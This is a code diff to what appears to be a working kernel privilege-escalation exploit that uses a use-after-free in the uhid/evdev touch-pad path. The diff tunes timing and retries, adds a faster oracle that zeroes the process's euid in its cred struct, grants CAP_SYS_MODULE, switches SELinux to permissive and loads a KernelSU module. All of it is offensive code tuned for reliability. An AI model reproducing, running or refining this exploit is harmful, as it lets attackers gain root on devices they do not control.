@@ -1693,6 +1693,61 @@ static int find_touch_node(const char old[MAXEV][16], int nold,
     return -1;
 }
 
+static long direct_env_ms(const char *name, long def, long lo, long hi) {
+    const char *v = getenv(name);
+    long n;
+
+    if (!v || !*v)
+        return def;
+    n = strtol(v, NULL, 0);
+    if (n < lo)
+        n = lo;
+    if (n > hi)
+        n = hi;
+    return n;
+}
+
+static int find_touch_node_wait(const char old[MAXEV][16], int nold,
+                                char *out, size_t outsz, char *nm,
+                                size_t nmsz, long timeout_ms) {
+    long dl = now_ms() + timeout_ms;
+
+    for (;;) {
+        if (find_touch_node(old, nold, out, outsz, nm, nmsz) == 0)
+            return 0;
+        if (now_ms() >= dl)
+            return -1;
+        usleep(2000);
+    }
+}
+
+/* Wait for the pad's evdev node (probe registered its inputs), skipping the
+ * already-known touch node path.  Returns 0 on found. */
+static int find_pad_event_wait(const char *skip_path, char *out, size_t outsz,
+                               long timeout_ms) {
+    long dl = now_ms() + timeout_ms;
+
+    for (;;) {
+        char cur[MAXEV][16];
+        int n = list_events(cur);
+
+        for (int i = 0; i < n; i++) {
+            char path[32];
+
+            snprintf(path, sizeof(path), "/dev/input/%s", cur[i]);
+            if (skip_path && !strcmp(path, skip_path))
+                continue;
+            if (event_phys_matches(path, PHYS_COMMON)) {
+                snprintf(out, outsz, "%s", path);
+                return 0;
+            }
+        }
+        if (now_ms() >= dl)
+            return -1;
+        usleep(2000);
+    }
+}
+
 /* --- CHAIN_DEBUG: read-only binding/trigger diagnostics (port) ------- */
 /*
  * The pad-triggered UAF step needs the kernel's wacom driver to claim BOTH
@@ -7009,11 +7064,13 @@ static void direct_pair_reset(void) {
 static int direct_uaf_write(unsigned long long target, int mode, long spray_n,
                             long spread_ms) {
     int fd_t = -1, fd_p = -1, evfd = -1;
-    char old[MAXEV][16], node[32] = "", nm[64] = "";
+    char old[MAXEV][16], node[32] = "", nm[64] = "", pad_node[32] = "";
     struct evdev_close_watch ecw = { .fd = -1, .wd = -1 };
     unsigned char *sp = malloc(g_prof.spray_len);
     int nold = list_events(old);
     int rc = -1;
+    long dev_wait = direct_env_ms("CVE99491_DEV_WAIT_MS", 300, 20, 3000);
+    long post_ms = direct_env_ms("CVE99491_POST_TRIGGER_MS", 10, 0, 1000);
 
     direct_pair_reset();
     if (!sp)
@@ -7026,8 +7083,8 @@ static int direct_uaf_write(unsigned long long target, int mode, long spray_n,
                     sizeof(rdesc_touch)) < 0)
         goto out;
     pump_until_start(fd_t, now_ms() + 2000);
-    usleep(120000);
-    if (find_touch_node(old, nold, node, sizeof(node), nm, sizeof(nm)) < 0)
+    if (find_touch_node_wait(old, nold, node, sizeof(node), nm, sizeof(nm),
+                             dev_wait) < 0)
         goto out;
     evfd = open(node, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
     if (evfd < 0)
@@ -7041,7 +7098,13 @@ static int direct_uaf_write(unsigned long long target, int mode, long spray_n,
                     sizeof(rdesc_pad)) < 0)
         goto out;
     pump_until_start(fd_p, now_ms() + 2000);
-    usleep(120000);
+    /* Wait until the pad probe has registered its inputs before freeing the
+     * touch input_dev, so the pad probe cannot steal the reclaimed slot. */
+    if (find_pad_event_wait(node, pad_node, sizeof(pad_node), dev_wait) < 0) {
+        /* Some descriptors may not expose a pad node; the bounded wait above
+         * already served as the probe settle, so continue as before. */
+    }
+    usleep(2000);
 
     build_direct_payload(sp, g_prof.spray_len, target, mode);
     /* Teardown touch, wait until InputReader dropped its evdev fd, then free
@@ -7078,7 +7141,8 @@ static int direct_uaf_write(unsigned long long target, int mode, long spray_n,
         rep[1] = (mode == DIRECT_WORD_V1) ? 0x02 : 0x03;
         (void)uhid_input_raw(fd_p, rep, sizeof(rep));
     }
-    usleep(150000);
+    if (post_ms > 0)
+        usleep((useconds_t)post_ms * 1000);
     rc = 0;
 out:
     if (evfd >= 0)
@@ -7226,6 +7290,23 @@ static int direct_child_probe_fsuid(pid_t child, int go, int st,
     return read_full(st, out, sizeof(*out));
 }
 
+static long direct_fast_spread_ms(const struct exp_opts *o) {
+    long fast = direct_env_ms("CVE99491_FAST_SPREAD_MS", 50, 1, 5000);
+
+    if (o->spread_ms > 0 && fast > o->spread_ms)
+        fast = o->spread_ms;
+    return fast;
+}
+
+/* First attempt uses the measured 50ms spread; retries use the profile's
+ * full spread (300ms) for reliability. */
+static int direct_write_attempt(unsigned long long target, int mode,
+                                const struct exp_opts *o, int t) {
+    long spread = (t == 0) ? direct_fast_spread_ms(o) : o->spread_ms;
+
+    return direct_uaf_write(target, mode, o->spray_n, spread);
+}
+
 /* euid oracle: V1 word at cred+0x12 -> sgid crossed, euid(+0x18) = 0. */
 static int direct_euid_oracle(pid_t child, int go, int st,
                               unsigned long long R, const struct exp_opts *o,
@@ -7233,13 +7314,33 @@ static int direct_euid_oracle(pid_t child, int go, int st,
     for (int t = 0; t < 4; t++) {
         uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
 
-        if (direct_uaf_write(R + 0x12, DIRECT_WORD_V1, o->spray_n,
-                             o->spread_ms) < 0)
+        if (direct_write_attempt(R + 0x12, DIRECT_WORD_V1, o, t) < 0)
             return -1;
         (*writes)++;
         if (direct_child_probe_ids(child, go, st, ids) < 0)
             return -1;
         printf("[*] euid try %d: uid=%u euid=%u gid=%u egid=%u\n", t + 1,
+               ids[0], ids[1], ids[2], ids[3]);
+        if (ids[1] == 0)
+            return 0;
+    }
+    return -1;
+}
+
+/* Fast oracle: zero word at cred+euid -> euid=egid=0; uid/gid stay 2000 and
+ * are not needed for the KSU module path (CAP_DAC_OVERRIDE + permissive). */
+static int direct_euid_oracle_fast(pid_t child, int go, int st,
+                                   unsigned long long R,
+                                   const struct exp_opts *o, int *writes) {
+    for (int t = 0; t < 4; t++) {
+        uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
+
+        if (direct_write_attempt(R + CR_EUID, DIRECT_WORD_ZERO, o, t) < 0)
+            return -1;
+        (*writes)++;
+        if (direct_child_probe_ids(child, go, st, ids) < 0)
+            return -1;
+        printf("[*] euid fast try %d: uid=%u euid=%u gid=%u egid=%u\n", t + 1,
                ids[0], ids[1], ids[2], ids[3]);
         if (ids[1] == 0)
             return 0;
@@ -7723,7 +7824,6 @@ static int direct_resolve_ksud(void) {
  * the documented trade-off while the AVC-node way is not calibrated yet. */
 static int direct_enforce_window(unsigned long long sel, const struct exp_opts *o,
                                  int open_window) {
-    long spray_n = o->spray_n, spread_ms = o->spread_ms;
     /*
      * Opening: zero word at sel-7 (98260/5.15 recipe).  The only in-struct
      * byte changed is enforcing (sym+0 -> 0); sym+1 (initialized) and all
@@ -7739,9 +7839,9 @@ static int direct_enforce_window(unsigned long long sel, const struct exp_opts *
     int want = open_window ? 0 : 1;
 
     for (int t = 0; t < 4; t++) {
-        if (direct_uaf_write(target, mode, spray_n, spread_ms) < 0)
+        if (direct_write_attempt(target, mode, o, t) < 0)
             return -1;
-        usleep(20000);
+        usleep(2000);
         if (selinux_enforce_now() == want)
             return 0;
     }
@@ -7758,6 +7858,7 @@ static int run_direct_root(const struct exp_opts *o, unsigned long long slide) {
     int go = -1, st = -1, writes = 0, caps_ok = 0, fsuid_ok = 0;
     int window = 0, live = 0, win_touched = 0;
     int used_cli = 0, ko_loaded = 0;
+    int full_ids = getenv("CVE99491_FULL_IDS") != NULL;
     int status = 0;
 
     signal(SIGHUP, SIG_IGN);
@@ -7774,8 +7875,14 @@ static int run_direct_root(const struct exp_opts *o, unsigned long long slide) {
         return 1;
 
     for (int round = 0; round < 3 && !R; round++) {
+        int orc = -1;
+
         R = direct_cred_leak(o, &child, &go, &st);
-        if (R && direct_euid_oracle(child, go, st, R, o, &writes) != 0) {
+        if (R)
+            orc = full_ids
+                ? direct_euid_oracle(child, go, st, R, o, &writes)
+                : direct_euid_oracle_fast(child, go, st, R, o, &writes);
+        if (R && orc != 0) {
             direct_child_kill(&child, &go, &st);
             R = 0;
         }
@@ -7787,48 +7894,53 @@ static int run_direct_root(const struct exp_opts *o, unsigned long long slide) {
     }
     printf("[+] cred cand=%#llx euid=0 (uaf_writes=%d)\n", R, writes);
 
-    /* fsuid/fsgid: zero word at cred+0x20 (SYN_REPORT vector) */
-    for (int t = 0; t < 4 && !fsuid_ok; t++) {
-        unsigned int fs = ~0u;
+    if (full_ids) {
+        /* fsuid/fsgid: zero word at cred+0x20 (SYN_REPORT vector) */
+        for (int t = 0; t < 4 && !fsuid_ok; t++) {
+            unsigned int fs = ~0u;
 
-        /* real uid/gid 与 suid/sgid 也清零：ksud late-load 与应用侧
-         * `su -c` 都以 real uid 判断，只有 euid=0 不够。 */
-        if (direct_uaf_write(R + 0x08, DIRECT_WORD_ZERO, o->spray_n,
-                             o->spread_ms) < 0)
-            goto fail;
-        writes++;
-        if (direct_uaf_write(R + 0x10, DIRECT_WORD_ZERO, o->spray_n,
-                             o->spread_ms) < 0)
-            goto fail;
-        writes++;
-        if (direct_uaf_write(R + 0x18, DIRECT_WORD_ZERO, o->spray_n,
-                             o->spread_ms) < 0)
-            goto fail;
-        writes++;
-        if (direct_uaf_write(R + 0x20, DIRECT_WORD_ZERO, o->spray_n,
-                             o->spread_ms) < 0)
-            break;
-        writes++;
-        {
-            uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
-            int ids0 = direct_child_probe_ids(child, go, st, ids) == 0;
+            /* real uid/gid 与 suid/sgid 也清零：ksud late-load 与应用侧
+             * `su -c` 都以 real uid 判断，只有 euid=0 不够。 */
+            if (direct_uaf_write(R + 0x08, DIRECT_WORD_ZERO, o->spray_n,
+                                 o->spread_ms) < 0)
+                goto fail;
+            writes++;
+            if (direct_uaf_write(R + 0x10, DIRECT_WORD_ZERO, o->spray_n,
+                                 o->spread_ms) < 0)
+                goto fail;
+            writes++;
+            if (direct_uaf_write(R + 0x18, DIRECT_WORD_ZERO, o->spray_n,
+                                 o->spread_ms) < 0)
+                goto fail;
+            writes++;
+            if (direct_uaf_write(R + 0x20, DIRECT_WORD_ZERO, o->spray_n,
+                                 o->spread_ms) < 0)
+                break;
+            writes++;
+            {
+                uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
+                int ids0 = direct_child_probe_ids(child, go, st, ids) == 0;
 
-            if (direct_child_probe_fsuid(child, go, st, &fs) == 0 &&
-                fs == 0 && ids0 && ids[0] == 0 && ids[1] == 0 &&
-                ids[2] == 0 && ids[3] == 0) {
-                fsuid_ok = 1;
-                printf("[*] ids: uid=%u euid=%u gid=%u egid=%u\n",
-                       ids[0], ids[1], ids[2], ids[3]);
-            } else {
-                printf("[*] ids try %d: uid=%u euid=%u gid=%u egid=%u "
-                       "fsuid=%u\n", t + 1, ids[0], ids[1], ids[2], ids[3],
-                       fs);
+                if (direct_child_probe_fsuid(child, go, st, &fs) == 0 &&
+                    fs == 0 && ids0 && ids[0] == 0 && ids[1] == 0 &&
+                    ids[2] == 0 && ids[3] == 0) {
+                    fsuid_ok = 1;
+                    printf("[*] ids: uid=%u euid=%u gid=%u egid=%u\n",
+                           ids[0], ids[1], ids[2], ids[3]);
+                } else {
+                    printf("[*] ids try %d: uid=%u euid=%u gid=%u egid=%u "
+                           "fsuid=%u\n", t + 1, ids[0], ids[1], ids[2],
+                           ids[3], fs);
+                }
             }
         }
+        printf("[%c] fsuid=0\n", fsuid_ok ? '+' : '-');
+        if (!fsuid_ok)
+            goto fail;
+    } else {
+        printf("[=] fast ids: skip uid/gid/suid/sgid/fsuid writes "
+               "(euid/caps/permissive only)\n");
     }
-    printf("[%c] fsuid=0\n", fsuid_ok ? '+' : '-');
-    if (!fsuid_ok)
-        goto fail;
 
     /* CAP_SYS_MODULE via V1 word at cred+0x3e -> cap_effective bit16 */
     for (int t = 0; t < 8 && !caps_ok; t++) {
@@ -7836,8 +7948,7 @@ static int run_direct_root(const struct exp_opts *o, unsigned long long slide) {
         unsigned long long eff = 0;
         char *p;
 
-        if (direct_uaf_write(R + 0x3e, DIRECT_WORD_V1, o->spray_n,
-                             o->spread_ms) < 0)
+        if (direct_write_attempt(R + 0x3e, DIRECT_WORD_V1, o, t) < 0)
             break;
         writes++;
         if (direct_child_probe_line(child, go, st, line, sizeof(line)) <= 0)
@@ -7957,10 +8068,10 @@ static int run_direct_root(const struct exp_opts *o, unsigned long long slide) {
             used_cli = 1;
         }
     }
-    for (int t = 0; t < 1200 && !live; t++) {
+    for (int t = 0; t < 6000 && !live; t++) {
         live = direct_read_module_live();
         if (!live)
-            usleep(50000);
+            usleep(10000);
     }
     if (!live) {
         int cst = 0;
